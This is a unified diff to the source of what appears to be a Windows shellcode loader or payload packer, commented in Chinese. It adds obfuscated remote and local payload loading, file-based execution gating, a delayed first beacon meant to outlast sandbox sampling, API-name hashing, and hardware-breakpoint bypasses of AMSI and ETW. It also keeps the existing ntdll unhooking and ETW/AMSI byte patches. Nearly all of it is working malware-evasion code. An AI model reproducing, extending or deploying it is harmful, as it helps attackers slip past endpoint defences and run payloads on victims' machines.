@@ -56,7 +56,17 @@ extern "C" const unsigned char g_embed_data[];
 extern "C" const unsigned int  g_embed_len;
 extern "C" const unsigned char g_embed_key;
 #elif defined(USE_REMOTE)
+#if defined(STROB)
+extern "C" const unsigned char g_remote_url_obf[];
+extern "C" const unsigned char g_remote_url_k[4];
+extern "C" const unsigned int  g_remote_url_n;
+#else
 extern "C" const char *g_remote_url;
+#endif
+extern "C" const unsigned char g_embed_key;
+#elif defined(USE_LOCAL)
+/* 分离加载：exe 内只放外置 payload 的相对路径 + 解密材料 */
+extern "C" const char *g_local_path;
 extern "C" const unsigned char g_embed_key;
 #endif
 
@@ -68,35 +78,70 @@ extern "C" const char g_b32_alpha[33];
 extern "C" const char *g_stomp_dll;   /* 用于模块踩踏的白 DLL 名 */
 #endif
 
-#if defined(ENC_CHACHA)
+/* 运行前置守卫（投放门禁，v2 多规则）。
+ * 每条规则: path + kind + 校验值。
+ *   kind 0 = require: 文件/目录必须存在
+ *   kind 1 = forbid : 文件/目录存在则不执行
+ *   kind 2 = sha256 : 文件存在且 SHA-256 与 val[32] 相等
+ *   kind 3 = minsize: 文件存在且大小 >= val32
+ * 路径为相对时，按「exe 所在目录」解析，而不是 CWD（双击/计划任务的 CWD 不可靠）。 */
+#if defined(GUARD_FILE)
+#define GUARD_MAX 8
+struct guard_rule_t {
+    const char *path;
+    int         kind;
+    unsigned int val32;
+    unsigned char hash[32];
+};
+extern "C" const guard_rule_t g_guard_rules[];
+extern "C" const unsigned int g_guard_rule_n;
+#endif
+
+#if defined(ENC_CHACHA) || defined(PAYLOAD_HMAC)
 extern "C" const unsigned char g_chacha_key[32];
 extern "C" const unsigned char g_chacha_nonce[12];
+#endif
+/* 远程/本地载荷 HMAC 完整性校验密钥（32 字节，chacha key 派生）。 */
+#if defined(PAYLOAD_HMAC)
+extern "C" const unsigned char g_hmac_key[32];
+#endif
+/* beacon 首连延迟（毫秒）；配合沙箱短采样窗口。 */
+#if defined(BEACON_DELAY)
+extern "C" const unsigned int g_beacon_delay_ms;
 #endif
 
 /* 防呆: 无控制台的 GUI 版必须是"内嵌/远程"模式。
  * 否则会掉进"文件传参"分支, 运行时因缺参数直接 return 2 — 表现为"双击没反应"。 */
 #if defined(GUI_MODE) && !defined(ENC_UUID) && !defined(ENC_B64) && \
     !defined(ENC_B32) && !defined(ENC_CHUNK) && !defined(ENC_RAW) && \
-    !defined(USE_REMOTE)
+    !defined(USE_REMOTE) && !defined(USE_LOCAL)
 #error "GUI 版缺少编码宏(ENC_*): 会被误编译成文件传参模式, 运行即退出"
+#endif
+
+/* 互斥组合在生成器侧校验，这里再加一道编译期兜底：C 侧对这两个宏没有
+ * "谁优先"的定义，同时定义会让 PROT_AUTO 的 VEH 变成死代码。 */
+#if defined(PROT_RWX) && defined(PROT_AUTO)
+#error "PROT_RWX 与 PROT_AUTO 互斥（生成器应只发一个）"
+#endif
+
+/* 踩踏会把白 DLL 的节改成 RW，再叠 RWX/auto 等于双重破坏 + 极强特征。 */
+#if defined(HARDEN_STOMP) && (defined(PROT_RWX) || defined(PROT_AUTO))
+#error "HARDEN_STOMP 只能与 protect=rx 组合"
 #endif
 
 /* ===================================================================== *
  *  日志                                                                 *
  * ===================================================================== */
-static FILE *g_log = NULL;
-
-static void log_open(void) { g_log = NULL; } /* log disabled */
+/* 日志只走 stdout。旧实现还有一个 `g_log` 文件句柄分支，但 log_open() 恒把
+ * 它置 NULL —— 那段 vfprintf 永远不会执行，是纯死代码，留着只会让人误以为
+ * 产物会往磁盘写日志（反而增加被文件监控抓到的风险）。 */
+static void log_open(void) {}
 
 static void logf_(const char *fmt, ...)
 {
     va_list ap;
     va_start(ap, fmt); vprintf(fmt, ap); va_end(ap);
     printf("\n"); fflush(stdout);
-    if (g_log) {
-        va_start(ap, fmt); vfprintf(g_log, fmt, ap); va_end(ap);
-        fputc('\n', g_log); fflush(g_log);
-    }
 }
 
 typedef int (WINAPI *pMessageBoxA)(HWND, LPCSTR, LPCSTR, UINT);
@@ -117,7 +162,15 @@ static void fatal(const char *msg)
         g_mb(NULL, msg, "loader", MB_ICONERROR | MB_SETFOREGROUND);
 #endif
     }
+#if defined(LOADER_DLL)
+    /* DLL 形态不能 exit()：那会走 CRT 终止流程，宿主可能是 rundll32 或
+     * 侧载它的正常程序，结果是「payload 没跑，宿主也死了」；若宿主正持
+     * loader lock，还会直接死锁。只结束当前线程 —— 失败即静默，
+     * 与「注入没成功就什么都不做」的语义一致。 */
+    ExitThread(1);
+#else
     exit(1);
+#endif
 }
 
 /* ===================================================================== *
@@ -264,6 +317,42 @@ static FARPROC api_by_hash(HMODULE mod, DWORD name_hash)
 
 #define R(mod, fn) api_by_hash(mod, djb2(fn))
 
+/* R_H: 与 R 等价，但参数是构建期算好的哈希常量。
+ * 生成器会把源码里的 "VirtualAlloc" 之类字面量整体替换成 H_VIRTUALALLOC，
+ * 于是 .rdata 里不再出现 API 名。未开启字符串混淆时生成器不插入 H_ 表，
+ * 此时 R_H 仍然可用（只是没人调用它）。 */
+#ifndef R_H
+#define R_H(mod, h) api_by_hash(mod, (DWORD)(h))
+#endif
+
+#if defined(STROB)
+/* 4 字节轮换 XOR 解码（表由 strob.cpp 提供）。
+ * 宽字符：每 2 字节还原一个 WCHAR；字节串（URL）：遇 NUL 停止。 */
+static void deobf_w4(const unsigned char *obf, unsigned int n,
+                     const unsigned char k[4], WCHAR *out, int cap)
+{
+    int o = 0;
+    for (unsigned i = 0; i + 1 < n && o < cap - 1; i += 2) {
+        unsigned char a = obf[i]     ^ k[i & 3];
+        unsigned char b = obf[i + 1] ^ k[(i + 1) & 3];
+        out[o++] = (WCHAR)(a | ((WCHAR)b << 8));
+    }
+    out[o] = 0;
+}
+
+static void deobf_a4(const unsigned char *obf, unsigned int n,
+                     const unsigned char k[4], char *out, unsigned int cap)
+{
+    unsigned int o = 0;
+    for (unsigned int i = 0; i < n && o + 1 < cap; i++) {
+        char c = (char)(obf[i] ^ k[i & 3]);
+        if (!c) break;
+        out[o++] = c;
+    }
+    out[o] = 0;
+}
+#endif /* STROB */
+
 /* 取模块全路径 (PEB LDR FullDllName) */
 static const WCHAR *mod_full_path(DWORD name_hash)
 {
@@ -379,14 +468,18 @@ static BYTE *make_stub(LONG ssn, HMODULE k32)
     return m;
 }
 
-static LONG resolve_ssn(const char *name)
+/* 按哈希解析 SSN —— 调用点传入 H_* 常量，源码里不出现 syscall 名字面量 */
+static LONG resolve_ssn_h(DWORD name_hash)
 {
-    BYTE *fn = (BYTE *)api_by_hash((HMODULE)g_nt, djb2(name));
+    BYTE *fn = (BYTE *)api_by_hash((HMODULE)g_nt, name_hash);
     if (!fn) return -1;
     LONG s = ssn_from_stub(fn);
     if (s >= 0) return s;
     return ssn_halos_gate(g_nt, fn);
 }
+
+/* 兼容入口：仍接受明文名（生成器未改写时的兜底路径） */
+static LONG resolve_ssn(const char *name) { return resolve_ssn_h(djb2(name)); }
 
 /* --------------------------------------------------------------------- *
  *  [E6] 磁盘版 SSN 解析                                                  *
@@ -465,13 +558,13 @@ static BYTE *file_export(BYTE *img, DWORD name_hash)
 }
 
 /* 从磁盘映像解析 SSN (含邻居推导兜底) */
-static LONG resolve_ssn_disk(const char *name, HMODULE k32)
+static LONG resolve_ssn_disk_h(DWORD name_hash, HMODULE k32)
 {
     DWORD sz = 0;
     BYTE *img = read_ntdll_file(k32, &sz);
     if (!img) { logf_("[E6] 读取磁盘 ntdll 失败"); return -1; }
     LONG s = -1;
-    BYTE *fn = file_export(img, djb2(name));
+    BYTE *fn = file_export(img, name_hash);
     if (fn) {
         s = ssn_from_stub(fn);
         if (s < 0) {
@@ -513,6 +606,12 @@ static LONG resolve_ssn_disk(const char *name, HMODULE k32)
     free(img);
     return s;
 }
+
+/* 兼容入口：仍接受明文名 */
+static LONG resolve_ssn_disk(const char *name, HMODULE k32)
+{
+    return resolve_ssn_disk_h(djb2(name), k32);
+}
 #endif /* _WIN64 && HARDEN_DISKSSN */
 
 /* ===================================================================== *
@@ -547,6 +646,7 @@ static int unhook_ntdll(BYTE *ntdll, HMODULE k32)
     typedef BOOL   (WINAPI *fnGetFileSizeEx)(HANDLE, PLARGE_INTEGER);
     typedef LPVOID (WINAPI *fnVirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
     typedef BOOL   (WINAPI *fnVirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+    typedef BOOL   (WINAPI *fnVirtualFree)(LPVOID, SIZE_T, DWORD);
 
     fnCreateFileW     cFile = (fnCreateFileW)R(k32, "CreateFileW");
     fnReadFile        rFile = (fnReadFile)R(k32, "ReadFile");
@@ -554,6 +654,7 @@ static int unhook_ntdll(BYTE *ntdll, HMODULE k32)
     fnGetFileSizeEx   gSize = (fnGetFileSizeEx)R(k32, "GetFileSizeEx");
     fnVirtualAlloc    vAll  = (fnVirtualAlloc)R(k32, "VirtualAlloc");
     fnVirtualProtect  vProt = (fnVirtualProtect)R(k32, "VirtualProtect");
+    fnVirtualFree     vFree = (fnVirtualFree)R(k32, "VirtualFree");
     if (!cFile || !rFile || !cHnd || !gSize || !vAll || !vProt) return 0;
 
     const WCHAR *path = mod_full_path(djb2("ntdll.dll"));
@@ -569,24 +670,34 @@ static int unhook_ntdll(BYTE *ntdll, HMODULE k32)
     DWORD got = 0;
     rFile(h, disk, (DWORD)sz.QuadPart, &got, NULL);
     cHnd(h);
-    if (got < 0x1000) return 0;
 
-    /* 磁盘映像里找 .text */
-    int dn = 0;
-    IMAGE_SECTION_HEADER *ds = pe_sections((BYTE *)disk, &dn);
-    if (!ds) return 0;
-    for (int i = 0; i < dn; i++) {
-        if (ds[i].Name[0] != '.') continue;
-        if (!(ds[i].Characteristics & IMAGE_SCN_MEM_EXECUTE)) continue;
-        BYTE *dst = ntdll + ds[i].VirtualAddress;
-        SIZE_T n = ds[i].SizeOfRawData;
-        DWORD old = 0;
-        if (!vProt(dst, n, PAGE_EXECUTE_READWRITE, &old)) continue;
-        memcpy(dst, (BYTE *)disk + ds[i].PointerToRawData, n);
-        vProt(dst, n, old, &old);
+    /* 这块 disk 是整份 ntdll（约 2MB）的 RW 拷贝。旧实现三条早退路径和成功
+     * 路径都不释放，于是进程里常驻一个「MZ 开头 + 2MB + MEM_PRIVATE + RW」的
+     * 区域 —— 内存取证一条 VirtualQuery 就能捞出来。统一在这里释放。 */
+    int ok = 0;
+    if (got >= 0x1000) {
+        int dn = 0;
+        IMAGE_SECTION_HEADER *ds = pe_sections((BYTE *)disk, &dn);
+        if (ds) {
+            for (int i = 0; i < dn; i++) {
+                if (ds[i].Name[0] != '.') continue;
+                if (!(ds[i].Characteristics & IMAGE_SCN_MEM_EXECUTE)) continue;
+                BYTE *dst = ntdll + ds[i].VirtualAddress;
+                SIZE_T n = ds[i].SizeOfRawData;
+                DWORD prev = 0;
+                if (!vProt(dst, n, PAGE_EXECUTE_READWRITE, &prev)) continue;
+                memcpy(dst, (BYTE *)disk + ds[i].PointerToRawData, n);
+                /* 恢复原保护：入参与出参必须是两个变量，否则第二次调用读到的是
+                 * 「更早的保护」而不是「刚改之前的保护」。 */
+                DWORD after = 0;
+                vProt(dst, n, prev, &after);
+            }
+            logf_("[E1] ntdll .text 已从磁盘还原");
+            ok = 1;
+        }
     }
-    logf_("[E1] ntdll .text 已从磁盘还原");
-    return 1;
+    if (vFree) vFree(disk, 0, MEM_RELEASE);
+    return ok;
 }
 #endif
 
@@ -598,12 +709,12 @@ static int patch_etw(BYTE *ntdll, HMODULE k32)
     fnVirtualProtect vProt = (fnVirtualProtect)R(k32, "VirtualProtect");
     if (!vProt) return 0;
     BYTE *p = (BYTE *)api_by_hash((HMODULE)ntdll, djb2("EtwEventWrite"));
-    if (!p) { logf_("[E2] EtwEventWrite 未找到"); return 0; }
-    DWORD old = 0;
-    if (!vProt(p, 1, PAGE_EXECUTE_READWRITE, &old)) return 0;
+    if (!p) { logf_("[E2] etw target 未找到"); return 0; }
+    DWORD prev = 0;
+    if (!vProt(p, 1, PAGE_EXECUTE_READWRITE, &prev)) return 0;
     p[0] = 0xC3;                          /* ret */
-    vProt(p, 1, old, &old);
-    logf_("[E2] EtwEventWrite 已屏蔽");
+    { DWORD after = 0; vProt(p, 1, prev, &after); }
+    logf_("[E2] etw 已屏蔽");
     return 1;
 }
 #endif
@@ -629,21 +740,28 @@ static int patch_etwti(BYTE *ntdll, HMODULE k32)
     DWORD *names = (DWORD *)(ntdll + exp->AddressOfNames);
     WORD *ords = (WORD *)(ntdll + exp->AddressOfNameOrdinals);
     DWORD *funcs = (DWORD *)(ntdll + exp->AddressOfFunctions);
-    static const char *targets[] = {
-        "EtwEventWrite", "EtwEventWriteEx", "EtwEventWriteFull",
-        "EtwEventWriteString", "EtwEventWriteTransfer",
-        "EtwEventActivityIdControl", "EtwEventRegister",
+    /* 用哈希比对代替 strcmp：.rdata 里不再出现 7 个 ETW 导出名。
+     * 生成器会把每处 djb2("...") 换成编译期常量。 */
+    /* 注意这里刻意用局部数组而不是 `static const DWORD targets[]`：
+     * djb2() 是运行期函数，函数局部 static 会引入 __cxa_guard_acquire 之类的
+     * 一次性初始化桩，在开启字符串去明文（STROB）后反而成为一处可识别的
+     * 初始化序列。7 个哈希重复计算的开销可以忽略。 */
+    const DWORD targets[] = {
+        djb2("EtwEventWrite"), djb2("EtwEventWriteEx"), djb2("EtwEventWriteFull"),
+        djb2("EtwEventWriteString"), djb2("EtwEventWriteTransfer"),
+        djb2("EtwEventActivityIdControl"), djb2("EtwEventRegister"),
     };
     int patched = 0;
     for (DWORD i = 0; i < exp->NumberOfNames; i++) {
         const char *nm = (const char *)(ntdll + names[i]);
         for (unsigned k = 0; k < sizeof(targets) / sizeof(targets[0]); k++) {
-            if (strcmp(nm, targets[k]) != 0) continue;
+            if (djb2(nm) != targets[k]) continue;
             BYTE *fn = ntdll + funcs[ords[i]];
-            DWORD old = 0;
-            if (vProt(fn, 1, PAGE_EXECUTE_READWRITE, &old)) {
+            DWORD prev = 0;
+            if (vProt(fn, 1, PAGE_EXECUTE_READWRITE, &prev)) {
                 fn[0] = 0xC3;
-                vProt(fn, 1, old, &old);
+                DWORD after = 0;
+                vProt(fn, 1, prev, &after);
                 patched++;
             }
             break;
@@ -667,16 +785,102 @@ static int patch_amsi(HMODULE k32)
     HMODULE amsi = lla("amsi.dll");
     if (!amsi) { logf_("[E2c] amsi.dll 未加载"); return 0; }
     BYTE *p = (BYTE *)api_by_hash(amsi, djb2("AmsiScanBuffer"));
-    if (!p) { logf_("[E2c] AmsiScanBuffer 未找到"); return 0; }
-    DWORD old = 0;
-    if (!vProt(p, 6, PAGE_EXECUTE_READWRITE, &old)) return 0;
+    if (!p) { logf_("[E2c] amsi target 未找到"); return 0; }
+    DWORD prev = 0;
+    if (!vProt(p, 6, PAGE_EXECUTE_READWRITE, &prev)) return 0;
     const BYTE stub[6] = {0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3};
     memcpy(p, stub, sizeof(stub));
-    vProt(p, 6, old, &old);
-    logf_("[E2c] AmsiScanBuffer 已屏蔽");
+    DWORD after = 0;
+    vProt(p, 6, prev, &after);
+    logf_("[E2c] amsi 已屏蔽");
     return 1;
 }
 #endif
+
+#if defined(_WIN64) && (defined(HARDEN_AMSI_HWBP) || defined(HARDEN_ETW_HWBP))
+/* [E2d] 硬件断点式屏蔽：不写任何代码字节，改为在目标函数入口挂 DR0/DR1，
+ * VEH 里改掉返回值并模拟 ret。
+ *
+ * 代价（必须知道）：DR 寄存器非零本身是可检测特征 —— 部分扫描器会枚举
+ * 调试寄存器。这是"用一类痕迹换另一类痕迹"：代码 patch 会被内存完整性
+ * 命中，HWBP 会被寄存器扫描命中。两种都实现，按目标环境选。
+ *
+ * 另一个限制：断点只对**当前线程**生效。若载荷在其他线程调用 AMSI，
+ * 需要在那些线程上重新 arm。 */
+static void   *g_hwbp_tgt[2] = { NULL, NULL };
+static ULONG64 g_hwbp_val[2] = { 0, 0 };
+static int     g_hwbp_n = 0;
+
+static LONG WINAPI hwbp_veh(PEXCEPTION_POINTERS ep)
+{
+    if (ep->ExceptionRecord->ExceptionCode == 0x80000004UL /* STATUS_SINGLE_STEP */) {
+        CONTEXT *c = ep->ContextRecord;
+        for (int i = 0; i < g_hwbp_n; i++) {
+            if (g_hwbp_tgt[i] && (void *)c->Rip == g_hwbp_tgt[i]) {
+                c->Rax = g_hwbp_val[i];
+                c->Rip = *(ULONG64 *)c->Rsp;   /* 模拟 ret */
+                c->Rsp += 8;
+                return EXCEPTION_CONTINUE_EXECUTION;
+            }
+        }
+    }
+    return EXCEPTION_CONTINUE_SEARCH;
+}
+
+static int hwbp_arm(HMODULE k32, void *target, ULONG64 retval)
+{
+    typedef void *(WINAPI *fnAVH)(ULONG, void *);
+    typedef BOOL  (WINAPI *fnGTC)(HANDLE, LPCONTEXT);
+    typedef BOOL  (WINAPI *fnSTC)(HANDLE, const CONTEXT *);
+    if (!target || g_hwbp_n >= 2) return 0;
+    fnAVH avh = (fnAVH)R_H(k32, djb2("AddVectoredExceptionHandler"));
+    fnGTC gtc = (fnGTC)R_H(k32, djb2("GetThreadContext"));
+    fnSTC stc = (fnSTC)R_H(k32, djb2("SetThreadContext"));
+    if (!avh || !gtc || !stc) return 0;
+    if (g_hwbp_n == 0 && !avh(1, (void *)hwbp_veh)) return 0;
+
+    CONTEXT c;
+    memset(&c, 0, sizeof(c));
+    c.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+    if (!gtc(GetCurrentThread(), &c)) { logf_("[E2d] GetThreadContext 失败"); return 0; }
+
+    int idx = g_hwbp_n;
+    g_hwbp_tgt[idx] = target;
+    g_hwbp_val[idx] = retval;
+    if (idx == 0) c.Dr0 = (DWORD64)(ULONG_PTR)target;
+    else          c.Dr1 = (DWORD64)(ULONG_PTR)target;
+    g_hwbp_n++;
+    /* LEN=00 / RW=00 = 执行断点；只置位已使用的 L0/L1，其余清零 */
+    c.Dr7 = 0;
+    if (g_hwbp_n >= 1) c.Dr7 |= 0x1UL;   /* L0 */
+    if (g_hwbp_n >= 2) c.Dr7 |= 0x4UL;   /* L1 */
+    if (!stc(GetCurrentThread(), &c)) { logf_("[E2d] SetThreadContext 失败"); return 0; }
+    return 1;
+}
+
+static int amsi_hwbp(HMODULE k32)
+{
+    typedef HMODULE (WINAPI *fnLLA)(LPCSTR);
+    fnLLA lla = (fnLLA)R_H(k32, djb2("LoadLibraryA"));
+    if (!lla) return 0;
+    HMODULE amsi = lla("amsi.dll");
+    if (!amsi) { logf_("[E2d] amsi.dll 未加载(非 .NET/脚本宿主)"); return 0; }
+    void *p = (void *)api_by_hash(amsi, djb2("AmsiScanBuffer"));
+    if (!p) { logf_("[E2d] amsi target 未找到"); return 0; }
+    if (!hwbp_arm(k32, p, 0x80070057UL)) return 0;
+    logf_("[E2d] amsi 已用硬件断点屏蔽 (DR0)");
+    return 1;
+}
+
+static int etw_hwbp(HMODULE k32)
+{
+    void *p = (void *)api_by_hash((HMODULE)g_nt, djb2("EtwEventWrite"));
+    if (!p) { logf_("[E2d] etw target 未找到"); return 0; }
+    if (!hwbp_arm(k32, p, 0UL)) return 0;
+    logf_("[E2d] etw 已用硬件断点屏蔽");
+    return 1;
+}
+#endif /* HARDEN_*_HWBP */
 
 #if defined(HARDEN_INDIRECT)
 /* [E3] 在 ntdll .text 里找 syscall;ret gadget, 让 syscall 指令本身来自 ntdll */
@@ -760,7 +964,9 @@ static int uuid_decode(const char *s, BYTE out[16])
 
 /* ------- Base64 / Base32 解码 (忽略非字母表字符, 自动跳过 '=' 与换行) ------- */
 #if defined(ENC_B64)
-static size_t b64_decode(const char *in, size_t n, BYTE *out)
+/* cap = 输出缓冲容量。旧签名没有容量，`out[o++]` 完全无界：
+ * 一旦生成器算错 g_embed_len（或产物被就地篡改），就是一次堆溢出。 */
+static size_t b64_decode(const char *in, size_t n, BYTE *out, size_t cap)
 {
     static const char *A =
         "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
@@ -775,14 +981,18 @@ static size_t b64_decode(const char *in, size_t n, BYTE *out)
         if (v < 0) continue;
         buf = (buf << 6) | (unsigned long)v;
         bits += 6;
-        if (bits >= 8) { bits -= 8; out[o++] = (BYTE)((buf >> bits) & 0xFF); }
+        if (bits >= 8) {
+            bits -= 8;
+            if (o >= cap) return o;          /* 截断而不是越界写 */
+            out[o++] = (BYTE)((buf >> bits) & 0xFF);
+        }
     }
     return o;
 }
 #endif
 
 #if defined(ENC_B32)
-static size_t b32_decode(const char *alpha, const char *in, size_t n, BYTE *out)
+static size_t b32_decode(const char *alpha, const char *in, size_t n, BYTE *out, size_t cap)
 {
     int rev[256];
     for (int i = 0; i < 256; i++) rev[i] = -1;
@@ -795,7 +1005,11 @@ static size_t b32_decode(const char *alpha, const char *in, size_t n, BYTE *out)
         if (v < 0) continue;
         buf = (buf << 5) | (unsigned long)v;
         bits += 5;
-        if (bits >= 8) { bits -= 8; out[o++] = (BYTE)((buf >> bits) & 0xFF); }
+        if (bits >= 8) {
+            bits -= 8;
+            if (o >= cap) return o;
+            out[o++] = (BYTE)((buf >> bits) & 0xFF);
+        }
     }
     return o;
 }
@@ -858,6 +1072,171 @@ static BYTE *load_file_payload(const char *path, size_t *out_len)
 }
 
 /* ===================================================================== *
+ *  紧凑 SHA-256（无 CRT 之外依赖）—— 供 guard hash 规则与 HMAC 使用。   *
+ *  与 Rust 侧 builder/hash.rs 同一算法，逐字节大端实现。                 *
+ * ===================================================================== */
+typedef struct { unsigned int h[8]; unsigned long long total; unsigned char buf[64]; unsigned int buflen; } sha256_ctx;
+
+static unsigned int ror32(unsigned int x, int n) { return (x >> n) | (x << (32 - n)); }
+static void sha256_block(sha256_ctx *c, const unsigned char *p)
+{
+    static const unsigned int K[64] = {
+        0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,
+        0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,
+        0xe49b69c1,0xefbe4786,0x0fc19dc6,0x240ca1cc,0x2de92c6f,0x4a7484aa,0x5cb0a9dc,0x76f988da,
+        0x983e5152,0xa831c66d,0xb00327c8,0xbf597fc7,0xc6e00bf3,0xd5a79147,0x06ca6351,0x14292967,
+        0x27b70a85,0x2e1b2138,0x4d2c6dfc,0x53380d13,0x650a7354,0x766a0abb,0x81c2c92e,0x92722c85,
+        0xa2bfe8a1,0xa81a664b,0xc24b8b70,0xc76c51a3,0xd192e819,0xd6990624,0xf40e3585,0x106aa070,
+        0x19a4c116,0x1e376c08,0x2748774c,0x34b0bcb5,0x391c0cb3,0x4ed8aa4a,0x5b9cca4f,0x682e6ff3,
+        0x748f82ee,0x78a5636f,0x84c87814,0x8cc70208,0x90befffa,0xa4506ceb,0xbef9a3f7,0xc67178f2
+    };
+    unsigned int w[64];
+    for (int i = 0; i < 16; i++)
+        w[i] = ((unsigned int)p[i*4] << 24) | ((unsigned int)p[i*4+1] << 16) |
+               ((unsigned int)p[i*4+2] << 8)  | (unsigned int)p[i*4+3];
+    for (int i = 16; i < 64; i++) {
+        unsigned int s0 = ror32(w[i-15],7) ^ ror32(w[i-15],18) ^ (w[i-15] >> 3);
+        unsigned int s1 = ror32(w[i-2],17) ^ ror32(w[i-2],19) ^ (w[i-2] >> 10);
+        w[i] = w[i-16] + s0 + w[i-7] + s1;
+    }
+    unsigned int a=c->h[0],b=c->h[1],cc=c->h[2],d=c->h[3],e=c->h[4],f=c->h[5],g=c->h[6],hh=c->h[7];
+    for (int i = 0; i < 64; i++) {
+        unsigned int S1 = ror32(e,6)^ror32(e,11)^ror32(e,25);
+        unsigned int ch = (e&f)^((~e)&g);
+        unsigned int t1 = hh+S1+ch+K[i]+w[i];
+        unsigned int S0 = ror32(a,2)^ror32(a,13)^ror32(a,22);
+        unsigned int maj=(a&b)^(a&cc)^(b&cc), t2=S0+maj;
+        hh=g; g=f; f=e; e=d+t1; d=cc; cc=b; b=a; a=t1+t2;
+    }
+    c->h[0]+=a; c->h[1]+=b; c->h[2]+=cc; c->h[3]+=d;
+    c->h[4]+=e; c->h[5]+=f; c->h[6]+=g; c->h[7]+=hh;
+}
+static void sha256_init(sha256_ctx *c)
+{
+    c->h[0]=0x6a09e667; c->h[1]=0xbb67ae85; c->h[2]=0x3c6ef372; c->h[3]=0xa54ff53a;
+    c->h[4]=0x510e527f; c->h[5]=0x9b05688c; c->h[6]=0x1f83d9ab; c->h[7]=0x5be0cd19;
+    c->total=0; c->buflen=0;
+}
+static void sha256_update(sha256_ctx *c, const unsigned char *p, size_t n)
+{
+    c->total += n;
+    while (n) {
+        unsigned int take = 64 - c->buflen;
+        if (take > n) take = (unsigned int)n;
+        memcpy(c->buf + c->buflen, p, take);
+        c->buflen += take; p += take; n -= take;
+        if (c->buflen == 64) { sha256_block(c, c->buf); c->buflen = 0; }
+    }
+}
+static void sha256_final(sha256_ctx *c, unsigned char out[32])
+{
+    unsigned long long bits = c->total * 8;
+    unsigned char pad = 0x80;
+    sha256_update(c, &pad, 1);
+    pad = 0;
+    while (c->buflen != 56) sha256_update(c, &pad, 1);
+    unsigned char lb[8];
+    for (int i = 0; i < 8; i++) lb[i] = (unsigned char)(bits >> (56 - i*8));
+    sha256_update(c, lb, 8);
+    for (int i = 0; i < 8; i++)
+        for (int j = 0; j < 4; j++) out[i*4+j] = (unsigned char)(c->h[i] >> (24 - j*8));
+}
+static void sha256_bytes(const unsigned char *p, size_t n, unsigned char out[32])
+{
+    sha256_ctx c; sha256_init(&c); sha256_update(&c, p, n); sha256_final(&c, out);
+}
+/* HMAC-SHA256(key, data)：block=64，ipad=0x36 opad=0x5c */
+static void hmac_sha256(const unsigned char *key, const unsigned char *data, size_t n, unsigned char out[32])
+{
+    unsigned char k[64], ipad[64], opad[64], inner[32];
+    memset(k, 0, sizeof(k));
+    memcpy(k, key, 32);
+    for (int i = 0; i < 64; i++) { ipad[i] = k[i] ^ 0x36; opad[i] = k[i] ^ 0x5c; }
+    sha256_ctx c; sha256_init(&c);
+    sha256_update(&c, ipad, 64); sha256_update(&c, data, n); sha256_final(&c, inner);
+    sha256_init(&c);
+    sha256_update(&c, opad, 64); sha256_update(&c, inner, 32); sha256_final(&c, out);
+}
+
+/* 把相对路径按 exe 所在目录绝对化；绝对路径原样复制。返回 1 成功。 */
+static int resolve_exe_path(HMODULE k32, const char *rel, char *out, size_t cap)
+{
+    typedef DWORD (WINAPI *fnGMFN)(HMODULE, LPSTR, DWORD);
+    fnGMFN get_mod = (fnGMFN)R(k32, "GetModuleFileNameA");
+    if (!rel || !*rel) return 0;
+    int is_abs = (rel[0] == '\\' || rel[0] == '/') || (rel[0] && rel[1] == ':');
+    if (is_abs) {
+        size_t n = 0;
+        while (rel[n] && n + 1 < cap) { out[n] = rel[n]; n++; }
+        out[n] = 0;
+        return 1;
+    }
+    if (!get_mod) return 0;
+    DWORD m = get_mod(NULL, out, (DWORD)cap);
+    if (m == 0 || m >= cap) return 0;
+    int cut = -1;
+    for (DWORD i = 0; i < m; i++) if (out[i] == '\\' || out[i] == '/') cut = (int)i;
+    size_t at = (cut >= 0) ? (size_t)cut + 1 : 0;
+    size_t n = 0;
+    while (rel[n] && at + n + 1 < cap) { out[at+n] = rel[n]; n++; }
+    out[at+n] = 0;
+    return 1;
+}
+
+/* ===================================================================== *
+ *  [T5b] 运行前置守卫（投放门禁 v2，多规则 + 内容校验）                  *
+ *  kind: 0=require 1=forbid 2=sha256 3=minsize                          *
+ *  解析不了 API 时保守处理：require/hash/minsize 判失败，forbid 判通过。 *
+ * ===================================================================== */
+#if defined(GUARD_FILE)
+static int guard_check(HMODULE k32)
+{
+    typedef DWORD (WINAPI *fnGFA)(LPCSTR);
+    fnGFA get_attr = (fnGFA)R(k32, "GetFileAttributesA");
+    if (!get_attr) return 0;   /* 无法判定，宁可不跑 */
+    if (!g_guard_rules || g_guard_rule_n == 0) return 1;
+
+    for (unsigned int i = 0; i < g_guard_rule_n && i < GUARD_MAX; i++) {
+        const guard_rule_t *r = &g_guard_rules[i];
+        char path[1024];
+        if (!resolve_exe_path(k32, r->path, path, sizeof(path))) return 0;
+        DWORD attr = get_attr(path);
+        int exists = (attr != 0xFFFFFFFFu);      /* INVALID_FILE_ATTRIBUTES */
+        int pass = 0;
+        switch (r->kind) {
+        case 1: pass = !exists; break;                       /* forbid */
+        case 0: pass = exists; break;                        /* require */
+        case 2: {                                            /* sha256 */
+            if (!exists) { pass = 0; break; }
+            size_t len = 0;
+            unsigned char *buf = read_whole(path, &len);
+            if (!buf) { pass = 0; break; }
+            unsigned char dig[32];
+            sha256_bytes(buf, len, dig);
+            free(buf);
+            pass = (memcmp(dig, r->hash, 32) == 0);
+            break;
+        }
+        case 3: {                                            /* minsize */
+            if (!exists) { pass = 0; break; }
+            WIN32_FILE_ATTRIBUTE_DATA ad;
+            typedef BOOL (WINAPI *fnGFAX)(LPCSTR, LPVOID);
+            fnGFAX gfax = (fnGFAX)R(k32, "GetFileAttributesExA");
+            if (!gfax || !gfax(path, &ad)) { pass = 0; break; }
+            unsigned long long sz = ((unsigned long long)ad.nFileSizeHigh << 32) | ad.nFileSizeLow;
+            pass = (sz >= r->val32);
+            break;
+        }
+        default: pass = exists; break;
+        }
+        logf_("[G] rule%u kind=%d path=%s exists=%d pass=%d", i, r->kind, path, exists, pass);
+        if (!pass) return 0;
+    }
+    return 1;
+}
+#endif /* GUARD_FILE */
+
+/* ===================================================================== *
  *  [T6] 反调试 / 反沙箱                                                 *
  * ===================================================================== */
